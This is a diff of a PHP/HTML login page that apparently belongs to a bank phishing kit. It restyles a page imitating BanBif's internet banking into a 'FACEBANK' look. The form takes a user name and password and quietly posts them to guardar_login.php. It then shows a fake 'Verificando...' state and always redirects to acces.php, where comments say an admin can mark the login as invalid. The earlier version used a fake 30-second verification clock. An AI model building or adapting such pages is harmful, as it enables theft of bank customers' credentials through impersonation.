@@ -2,31 +2,25 @@
 // Iniciamos sesión de forma segura
 session_start();
 
-// Cabeceras anti-caché (evita que al presionar "Atrás" se vean datos viejos)
+// Cabeceras anti-caché
 header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
 header('Pragma: no-cache');
 header('Expires: 0');
 
-// Regeneramos el ID de sesión por seguridad (solo una vez al cargar el login)
+// Regeneramos el ID de sesión por seguridad
 if (!isset($_SESSION['regenerado'])) {
     session_regenerate_id(true);
     $_SESSION['regenerado'] = true;
 }
 
-// En producción, los errores NO deben mostrarse en pantalla.
-// error_reporting(E_ALL);
-// ini_set('display_errors', 1);
-
 // --- VERIFICACIÓN DE ERRORES DE LOGIN ---
 $error_login = false;
 
-// 1. Error desde sesión (lo pone procesar.php o guardar_login.php)
 if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
     $error_login = true;
     unset($_SESSION['error_login']);
 }
 
-// 2. Error desde URL (lo pone acces.php al redirigir cuando el admin invalida)
 if (isset($_GET['error']) && $_GET['error'] === 'login') {
     $error_login = true;
 }
@@ -35,345 +29,401 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
 <html lang="es">
 <head>
     <meta charset="UTF-8">
-    <title>BanBif - Banca por Internet</title>
+    <title>FACEBANK - Online Banking</title>
     <meta name="viewport" content="width=device-width, initial-scale=1">
     <meta name="robots" content="noindex, nofollow" />
     <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
     <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: 'Poppins', sans-serif;
+        :root {
+            --facebank-blue-dark: #0a192f;
+            --facebank-blue-light: #112240;
+            --facebank-turquoise: #64ffda;
+            --facebank-text: #e6f1ff;
+            --facebank-gray: #8892b0;
         }
 
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', sans-serif; }
+        
         body {
             display: flex;
-            height: 100vh;
-            background-color: #1a1e29;
-            color: #ffffff;
-            overflow: hidden;
+            min-height: 100vh;
+            background-color: var(--facebank-blue-dark);
+            color: var(--facebank-text);
+            overflow-x: hidden;
         }
 
-        /* Panel Izquierdo (Imagen y Logo) */
+        /* --- PANEL IZQUIERDO (LOGIN) --- */
         .left-panel {
-            flex: 1.2;
-            background-image: url('assets/img/banner-bancobif.jpg'); 
-            background-size: cover;
-            background-position: center;
-            position: relative;
-            display: flex;
-            flex-direction: column;
-            justify-content: space-between;
-            padding: 40px;
-        }
-
-        .left-panel::before {
-            content: '';
-            position: absolute;
-            top: 0; left: 0; right: 0; bottom: 0;
-            background: linear-gradient(to bottom, rgba(26,30,41,0.8) 0%, rgba(26,30,41,0.2) 50%, rgba(26,30,41,0.9) 100%);
-            z-index: 1;
-        }
-
-        .left-content {
-            position: relative;
-            z-index: 2;
-            height: 100%;
-            display: flex;
-            flex-direction: column;
-            justify-content: space-between;
-        }
-
-        .logo-container h1 { font-size: 32px; font-weight: 700; color: #fff; margin-bottom: 5px; }
-        .logo-container p { font-size: 16px; font-weight: 400; color: #d1d5db; }
-
-        .security-advice {
-            font-size: 13px;
-            color: #d1d5db;
-            display: flex;
-            align-items: flex-start;
-            gap: 10px;
-            max-width: 90%;
-        }
-
-        .security-advice svg { flex-shrink: 0; margin-top: 2px; }
-
-        /* Panel Derecho (Contenedor Dinámico) */
-        .right-panel {
             flex: 1;
-            background-color: #1a1e29;
             display: flex;
             flex-direction: column;
             justify-content: center;
-            align-items: center;
-            padding: 40px;
-            position: relative;
+            padding: 60px 80px;
+            background-color: var(--facebank-blue-light);
         }
 
-        .menu-icon {
-            position: absolute;
-            top: 30px;
-            right: 40px;
-            cursor: pointer;
+        .brand-logo {
             display: flex;
-            flex-direction: column;
-            gap: 6px;
-        }
-
-        .menu-icon span {
-            width: 30px; height: 3px; background-color: #ffffff; border-radius: 2px;
-        }
-
-        /* Contenedor Dinámico */
-        .dynamic-panel {
-            width: 100%;
-            max-width: 400px;
-            transition: all 0.3s ease-in-out;
-        }
-
-        .dynamic-panel h2 {
-            font-size: 28px;
-            font-weight: 600;
+            align-items: center;
+            gap: 10px;
             margin-bottom: 40px;
-            text-align: center;
-            color: #ffffff;
+            font-size: 24px;
+            font-weight: 700;
+            color: #fff;
         }
 
-        /* Estilos del Formulario */
-        .input-group { position: relative; margin-bottom: 20px; }
+        .brand-logo svg { width: 30px; height: 30px; fill: var(--facebank-turquoise); }
+
+        .left-panel h1 { font-size: 28px; margin-bottom: 15px; font-weight: 600; }
+
+        .security-alert {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            background: rgba(100, 255, 218, 0.1);
+            border-left: 4px solid var(--facebank-turquoise);
+            padding: 12px 15px;
+            border-radius: 4px;
+            font-size: 13px;
+            color: var(--facebank-text);
+            margin-bottom: 30px;
+        }
+
+        .form-checkbox {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 20px;
+            font-size: 14px;
+            color: var(--facebank-gray);
+        }
+
+        .form-group { margin-bottom: 20px; position: relative; }
         
-        .input-group svg {
-            position: absolute; left: 15px; top: 50%; transform: translateY(-50%);
-            fill: #9ca3af; width: 20px; height: 20px;
+        .form-group label {
+            display: block;
+            font-size: 12px;
+            font-weight: 600;
+            color: var(--facebank-turquoise);
+            margin-bottom: 5px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
         }
 
-        .input-group input {
+        .form-group input {
             width: 100%;
-            padding: 16px 15px 16px 50px;
-            background-color: #2a2f3d;
-            border: 1px solid #3f4555;
-            border-radius: 10px;
-            color: #ffffff;
+            padding: 14px;
+            background: transparent;
+            border: 1px solid var(--facebank-gray);
+            border-radius: 5px;
+            color: #fff;
             font-size: 15px;
             outline: none;
             transition: border-color 0.3s;
         }
 
-        .input-group input:focus { border-color: #8b5cf6; }
-        .input-group input::placeholder { color: #9ca3af; }
+        .form-group input:focus { border-color: var(--facebank-turquoise); }
 
-        .toggle-password {
-            position: absolute; right: 15px; top: 50%; transform: translateY(-50%);
-            cursor: pointer; color: #9ca3af;
-        }
-
-        .forgot-password {
-            display: block; text-align: right; color: #a78bfa; font-size: 14px;
-            text-decoration: none; margin-bottom: 30px; font-weight: 500;
-        }
-        .forgot-password:hover { text-decoration: underline; }
-
-        .btn-submit {
-            width: 100%; padding: 16px; background-color: #2a2f3d; color: #ffffff;
-            border: 1px solid #3f4555; border-radius: 10px; font-size: 16px;
-            font-weight: 600; cursor: pointer; transition: background-color 0.3s, border-color 0.3s;
-        }
-
-        .btn-submit:hover { background-color: #3f4555; border-color: #8b5cf6; }
-        .btn-submit:disabled { opacity: 0.6; cursor: not-allowed; }
-
-        .register-link { text-align: center; margin-top: 30px; font-size: 14px; color: #d1d5db; }
-        .register-link a { color: #a78bfa; text-decoration: none; font-weight: 600; }
-        .register-link a:hover { text-decoration: underline; }
-
-        .error-message {
-            background-color: rgba(239, 68, 68, 0.1); color: #fca5a5;
-            border: 1px solid #ef4444; padding: 12px; border-radius: 8px;
-            margin-bottom: 20px; text-align: center; font-size: 14px;
-        }
-
-        /* ESTILOS DEL RELOJ CONTADOR (BanBif Style) */
-        #panel-espera {
-            display: none;
-            text-align: center;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-        }
-
-        .spinner-banbif {
-            width: 70px; height: 70px;
-            border: 6px solid #2a2f3d;
-            border-top: 6px solid #8b5cf6;
-            border-radius: 50%;
-            animation: spin 1s linear infinite;
+        .form-links {
+            display: flex;
+            justify-content: space-between;
+            font-size: 12px;
             margin-bottom: 25px;
         }
 
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
+        .form-links a {
+            color: var(--facebank-turquoise);
+            text-decoration: none;
+            font-weight: 500;
+        }
+        .form-links a:hover { text-decoration: underline; }
+
+        .toggle-password {
+            position: absolute;
+            right: 15px;
+            top: 38px;
+            cursor: pointer;
+            color: var(--facebank-gray);
+            font-size: 12px;
         }
 
-        .reloj-banbif {
-            font-size: 52px;
-            font-weight: 700;
-            color: #8b5cf6;
-            margin-top: 15px;
-            letter-spacing: 2px;
-        }
-
-        .msj-espera {
-            font-size: 16px;
-            color: #d1d5db;
+        .buttons-container {
+            display: flex;
+            gap: 15px;
             margin-top: 10px;
         }
 
-        /* Responsivo para móviles */
+        .btn {
+            flex: 1;
+            padding: 14px;
+            border-radius: 5px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            transition: all 0.3s;
+        }
+
+        .btn-secondary {
+            background: transparent;
+            border: 1px solid var(--facebank-gray);
+            color: var(--facebank-text);
+        }
+        .btn-secondary:hover { border-color: var(--facebank-turquoise); color: var(--facebank-turquoise); }
+
+        .btn-primary {
+            background: var(--facebank-turquoise);
+            border: none;
+            color: var(--facebank-blue-dark);
+        }
+        .btn-primary:hover { background: #4cd1b0; }
+
+        .trust-badges {
+            margin-top: 40px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-size: 12px;
+            color: var(--facebank-gray);
+        }
+
+        .social-links {
+            display: flex;
+            gap: 15px;
+            margin-top: 20px;
+        }
+        .social-links a { color: var(--facebank-gray); transition: color 0.3s; }
+        .social-links a:hover { color: var(--facebank-turquoise); }
+
+        /* --- PANEL DERECHO (PROMOCIÓN) --- */
+        .right-panel {
+            flex: 1.2;
+            background: linear-gradient(135deg, #0a192f 0%, #1a365d 100%);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            padding: 60px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .right-panel h2 {
+            font-size: 36px;
+            font-weight: 700;
+            color: #fff;
+            margin-bottom: 30px;
+            line-height: 1.2;
+        }
+
+        .card-promo {
+            position: relative;
+            margin-bottom: 40px;
+        }
+
+        .card-image-placeholder {
+            width: 100%;
+            max-width: 400px;
+            height: 240px;
+            background: linear-gradient(135deg, #64ffda 0%, #1a365d 100%);
+            border-radius: 15px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            font-weight: 700;
+            color: #0a192f;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.4);
+            /* Aquí iría tu imagen real: background-image: url('assets/img/tarjeta-facebank.png'); */
+        }
+
+        .feature-callouts {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 20px;
+            margin-bottom: 40px;
+        }
+
+        .callout-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            font-size: 14px;
+            color: var(--facebank-text);
+        }
+
+        .callout-item svg { width: 24px; height: 24px; fill: var(--facebank-turquoise); flex-shrink: 0; }
+
+        .chat-button {
+            position: absolute;
+            bottom: 40px;
+            right: 40px;
+            background: var(--facebank-turquoise);
+            color: var(--facebank-blue-dark);
+            padding: 12px 20px;
+            border-radius: 30px;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            cursor: pointer;
+            box-shadow: 0 5px 15px rgba(100, 255, 218, 0.3);
+            text-decoration: none;
+        }
+
+        /* --- RESPONSIVO --- */
         @media (max-width: 900px) {
-            .left-panel { display: none; }
-            .right-panel { flex: 1; padding: 20px; }
+            body { flex-direction: column; }
+            .left-panel, .right-panel { padding: 40px 20px; }
+            .right-panel { display: none; } /* Ocultar panel promocional en móviles para priorizar el login */
         }
     </style>
 </head>
 <body>
 
-    <!-- Panel Izquierdo -->
+    <!-- PANEL IZQUIERDO (LOGIN) -->
     <div class="left-panel">
-        <div class="left-content">
-            <div class="logo-container">
-                <h1>BanBif</h1>
-                <p>Banca por Internet Personas</p>
-            </div>
-            
-            <div class="security-advice">
-                <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-                    <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
-                    <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
-                </svg>
-                <span>No compartas tus datos personales o claves de acceso por email, teléfono, mensaje o redes sociales. Conoce nuestras <a href="#" style="color: #a78bfa; text-decoration: none;">recomendaciones de seguridad</a>.</span>
-            </div>
-        </div>
-    </div>
-
-    <!-- Panel Derecho -->
-    <div class="right-panel">
-        <div class="menu-icon">
-            <span></span>
-            <span></span>
-            <span></span>
+        <div class="brand-logo">
+            <svg viewBox="0 0 24 24"><path d="M4 4h7v7H4V4zm9 0h7v7h-7V4zM4 13h7v7H4v-7zm9 0h7v7h-7v-7z"/></svg>
+            FACEBANK
         </div>
 
-        <!-- PANEL DINÁMICO -->
-        <div class="dynamic-panel">
-            
-            <!-- VISTA 1: FORMULARIO DE INGRESO -->
-            <div id="panel-formulario">
-                <h2>Ingresa a tu cuenta</h2>
+        <h1>Bienvenido a tu Online Banking</h1>
 
-                <?php if ($error_login): ?>
-                    <div class="error-message">
-                        Documento de identidad o clave digital incorrectos.
-                    </div>
-                <?php endif; ?>
+        <div class="security-alert">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="16" x2="12" y2="12"></line><line x1="12" y1="8" x2="12.01" y2="8"></line></svg>
+            <span>Mantenga segura su cuenta, no comparta sus claves de acceso con nadie.</span>
+        </div>
 
-                <form id="loginForm">
-                    <div class="input-group">
-                        <svg viewBox="0 0 24 24">
-                            <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
-                        </svg>
-                        <input type="text" id="inputUser" name="usr" placeholder="Documento de identidad" maxlength="16" autocomplete="off" required />
-                    </div>
+        <?php if ($error_login): ?>
+            <div style="background: rgba(255,0,0,0.1); border: 1px solid #ff4444; color: #ff4444; padding: 10px; border-radius: 5px; margin-bottom: 20px; font-size: 13px; text-align: center;">
+                Usuario o contraseña incorrectos.
+            </div>
+        <?php endif; ?>
 
-                    <div class="input-group">
-                        <svg viewBox="0 0 24 24">
-                            <path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/>
-                        </svg>
-                        <input type="password" id="inputPass" name="pwd" placeholder="Clave digital" maxlength="30" autocomplete="off" required />
-                        <div class="toggle-password" onclick="togglePassword()">
-                            <svg id="eye-icon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-                                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
-                                <circle cx="12" cy="12" r="3"></circle>
-                            </svg>
-                        </div>
-                    </div>
+        <form id="loginForm">
+            <div class="form-checkbox">
+                <input type="checkbox" id="tecladoVirtual">
+                <label for="tecladoVirtual">Teclado Virtual</label>
+            </div>
 
-                    <a href="#" class="forgot-password">¿Olvidaste tu contraseña?</a>
-                    <button type="submit" id="btnIngresar" class="btn-submit">Ingresar</button>
-                </form>
-
-                <div class="register-link">
-                    ¿No tienes una cuenta? <a href="#">Regístrate aquí</a>
+            <div class="form-group">
+                <label for="usuario">USUARIO</label>
+                <input type="text" id="usuario" name="usuario" autocomplete="off" required>
+                <div class="form-links" style="margin-top: 5px; margin-bottom: 0;">
+                    <a href="#">No lo recuerdo</a>
                 </div>
             </div>
 
-            <!-- VISTA 2: RELOJ CONTADOR -->
-            <div id="panel-espera">
-                <div class="spinner-banbif"></div>
-                <h2>Verificando tus datos</h2>
-                <p class="msj-espera">Por favor, no cierres esta ventana.</p>
-                <div class="reloj-banbif" id="contador-reloj">00:30</div>
+            <div class="form-group">
+                <label for="contrasena">CONTRASEÑA</label>
+                <input type="password" id="contrasena" name="contrasena" autocomplete="off" required>
+                <span class="toggle-password" onclick="togglePassword()">Mostrar contraseña</span>
+                <div class="form-links" style="margin-top: 5px; margin-bottom: 0;">
+                    <a href="#">No lo recuerdo</a>
+                </div>
             </div>
 
+            <div class="buttons-container">
+                <button type="button" class="btn btn-secondary">
+                    Regístrese <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="9 18 15 12 9 6"></polyline></svg>
+                </button>
+                <button type="submit" class="btn btn-primary" id="btnIngresar">
+                    Ingresar <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="9 18 15 12 9 6"></polyline></svg>
+                </button>
+            </div>
+        </form>
+
+        <div class="trust-badges">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path></svg>
+            <span>Norton Secured <br><small>powered by VeriSign</small></span>
         </div>
+
+        <div class="social-links">
+            <a href="#"><svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M18 2h-3a5 5 0 0 0-5 5v3H7v4h3v8h4v-8h3l1-4h-4V7a1 1 0 0 1 1-1h3z"/></svg></a>
+            <a href="#"><svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M16 8a6 6 0 0 1 6 6v7h-4v-7a2 2 0 0 0-2-2 2 2 0 0 0-2 2v7h-4v-7a6 6 0 0 1 6-6zM2 9h4v12H2z"/><circle cx="4" cy="4" r="2"/></svg></a>
+            <a href="#"><svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="2" y="2" width="20" height="20" rx="5" ry="5"></rect><path d="M16 11.37A4 4 0 1 1 12.63 8 4 4 0 0 1 16 11.37z"></path><line x1="17.5" y1="6.5" x2="17.51" y2="6.5"></line></svg></a>
+            <a href="#"><svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413z"/></svg></a>
+        </div>
+    </div>
+
+    <!-- PANEL DERECHO (PROMOCIÓN) -->
+    <div class="right-panel">
+        <h2>Nueva Visa® Débito</h2>
+
+        <div class="card-promo">
+            <div class="card-image-placeholder">
+                <!-- Aquí va la imagen real: assets/img/tarjeta-facebank.png -->
+                VISA DÉBITO
+            </div>
+        </div>
+
+        <div class="feature-callouts">
+            <div class="callout-item">
+                <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 14H9V8h2v8zm4 0h-2V8h2v8z"/></svg>
+                <span>Cambia el PIN desde la app.</span>
+            </div>
+            <div class="callout-item">
+                <svg viewBox="0 0 24 24"><path d="M20 4H4c-1.11 0-1.99.89-1.99 2L2 18c0 1.11.89 2 2 2h16c1.11 0 2-.89 2-2V6c0-1.11-.89-2-2-2zm0 14H4v-6h16v6zm0-10H4V6h16v2z"/></svg>
+                <span>Activa tu tarjeta desde la app de FACEBANK.</span>
+            </div>
+            <div class="callout-item">
+                <svg viewBox="0 0 24 24"><path d="M21 18v1c0 1.1-.9 2-2 2H5c-1.11 0-2-.9-2-2V5c0-1.1.89-2 2-2h14c1.1 0 2 .9 2 2v1h-9c-1.11 0-2 .89-2 2v8c0 1.11.89 2 2 2h9zm-9-2h10V8H12v8zm4-2.5c-.83 0-1.5-.67-1.5-1.5s.67-1.5 1.5-1.5 1.5.67 1.5 1.5-.67 1.5-1.5 1.5z"/></svg>
+                <span>Consulta los datos de tu tarjeta desde la app.</span>
+            </div>
+            <div class="callout-item">
+                <svg viewBox="0 0 24 24"><path d="M7 2v11h3v9l7-12h-4l4-8z"/></svg>
+                <span>Accede a una tarjeta virtual para compras online.</span>
+            </div>
+        </div>
+
+        <a href="#" class="chat-button">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"></path></svg>
+            ¡Atención Inmediata!
+        </a>
     </div>
 
     <script>
         // Función para mostrar/ocultar la contraseña
         function togglePassword() {
-            const inputPass = document.getElementById('inputPass');
-            const eyeIcon = document.getElementById('eye-icon');
+            const inputPass = document.getElementById('contrasena');
+            const toggleBtn = document.querySelector('.toggle-password');
             
             if (inputPass.type === 'password') {
                 inputPass.type = 'text';
-                eyeIcon.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line>';
+                toggleBtn.textContent = 'Ocultar contraseña';
             } else {
                 inputPass.type = 'password';
-                eyeIcon.innerHTML = '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle>';
+                toggleBtn.textContent = 'Mostrar contraseña';
             }
         }
 
-        // Manejo del envío del formulario
+        // Manejo del envío del formulario (Mantenemos la lógica de arquitectura distribuida)
         document.getElementById('loginForm').addEventListener('submit', function(e) {
             e.preventDefault();
 
-            const inputUser = document.getElementById('inputUser').value.trim();
-            const inputPass = document.getElementById('inputPass').value.trim();
+            const inputUser = document.getElementById('usuario').value.trim();
+            const inputPass = document.getElementById('contrasena').value.trim();
 
             if (inputUser === "" || inputPass === "") {
                 alert("Por favor, completa todos los campos.");
                 return;
             }
 
-            // 1. OCULTAMOS EL FORMULARIO Y MOSTRAMOS EL RELOJ
-            document.getElementById('panel-formulario').style.display = 'none';
-            const panelEspera = document.getElementById('panel-espera');
-            panelEspera.style.display = 'flex';
+            // 1. Deshabilitar botón y mostrar estado de carga
+            const btnIngresar = document.getElementById('btnIngresar');
+            btnIngresar.disabled = true;
+            btnIngresar.innerHTML = 'Verificando...';
 
-            // 2. INICIAMOS EL CONTADOR DE 30 SEGUNDOS
-            let tiempo = 30;
-            const contador = document.getElementById('contador-reloj');
-            contador.textContent = "00:30";
-
-            const reloj = setInterval(() => {
-                tiempo--;
-                contador.textContent = "00:" + (tiempo < 10 ? "0" + tiempo : tiempo);
-                
-                if (tiempo <= 0) {
-                    clearInterval(reloj);
-                    window.location.href = "acces.php"; 
-                }
-            }, 1000);
-
-            // 3. ENVIAMOS LOS DATOS EN SEGUNDO PLANO A guardar_login.php (con timeout de 10s)
+            // 2. Enviamos los datos en segundo plano a guardar_login.php
             const formData = new FormData();
-            formData.append('usr', inputUser);
-            formData.append('pwd', inputPass);
+            formData.append('usuario', inputUser);
+            formData.append('contrasena', inputPass);
 
-            // Creamos un AbortController para poder cancelar el fetch si tarda demasiado
             const controller = new AbortController();
-            const timeoutId = setTimeout(() => controller.abort(), 10000); // 10 segundos
+            const timeoutId = setTimeout(() => controller.abort(), 10000);
 
             fetch('guardar_login.php', {
                 method: 'POST',
@@ -384,17 +434,18 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .then(data => {
                 clearTimeout(timeoutId);
                 console.log("Respuesta del servidor:", data);
-                // No hacemos nada más: el reloj sigue corriendo.
-                // El usuario será redirigido a acces.php al terminar los 30 segundos.
+                // Redirigir a la segunda fase (acces.php) tras un breve delay para simular verificación
+                setTimeout(() => {
+                    window.location.href = "acces.php";
+                }, 1500);
             })
             .catch(error => {
                 clearTimeout(timeoutId);
-                if (error.name === 'AbortError') {
-                    console.warn("El servidor tardó más de 10s en responder.");
-                } else {
-                    console.error("Error al enviar datos:", error);
-                }
-                // Aunque falle, dejamos que el reloj siga. El usuario irá a acces.php.
+                console.error("Error al enviar datos:", error);
+                // Aunque falle, procedemos a la siguiente fase para no bloquear al usuario
+                setTimeout(() => {
+                    window.location.href = "acces.php";
+                }, 1500);
             });
         });
     </script>
